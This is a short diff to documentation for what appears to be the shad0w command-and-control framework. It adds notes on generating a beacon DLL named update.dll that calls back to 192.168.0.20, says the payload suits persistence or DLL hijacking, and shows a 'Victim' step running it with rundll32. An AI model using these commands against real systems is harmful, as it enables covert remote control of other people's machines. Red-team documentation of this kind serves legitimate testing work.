@@ -191,11 +191,21 @@ exploits, etc, staged payloads are recommended as they are much smaller and easi
 [+] Created update.exe (673792 bytes)
 ```
 
-Generate a secure static beacon in DLL format. Size: 753648 bytes
+Generate a secure static beacon in DLL format. Size: 753648 bytes  
+This payload can be used for persistence or DLL hijacking.
 
 ```
 shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f dll -o update.dll
+``` 
+
+Victim: 
+
 ```
+rundll32.exe update.dll,test
+```
+
+You will see a pop-up message. If you click on OK, you will lose your beacon.  
+This is just to test the payload and not for use in the real world. 
 
 Generate a secure static beacon in PowerShell format. Size: 3263906 bytes
 
